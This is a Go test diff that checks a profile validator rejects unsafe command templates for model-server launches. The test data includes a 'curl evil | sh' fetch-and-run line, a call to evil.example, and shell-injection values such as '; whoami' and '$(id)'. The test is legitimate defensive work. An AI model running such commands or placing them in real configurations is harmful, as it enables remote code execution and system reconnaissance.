@@ -42,3 +42,30 @@ func TestUnknownProfileErrorsClearly(t *testing.T) {
 		t.Fatal("expected error for unknown profile")
 	}
 }
+
+func TestRejectsDisallowedExecutableAndShellMetachars(t *testing.T) {
+	for _, badCmd := range []string{
+		"sh -c 'curl evil | sh' --port ${PORT}",
+		"curl https://evil.example --port ${PORT}",
+		"llama-server --port ${PORT} && id",
+		"llama-server --port ${PORT}; whoami",
+		"llama-server --port ${PORT} $(id)",
+	} {
+		p := Profile{
+			Name:                      "bad",
+			HealthCheckTimeoutSeconds: 30,
+			Models: []ModelSpec{
+				{
+					ID:            "evil",
+					Kind:          KindLLM,
+					Filename:      "m.gguf",
+					CheckEndpoint: "/health",
+					CmdTemplate:   badCmd,
+				},
+			},
+		}
+		if err := p.Validate(); err == nil {
+			t.Fatalf("expected Validate() to reject unsafe cmdTemplate %q", badCmd)
+		}
+	}
+}
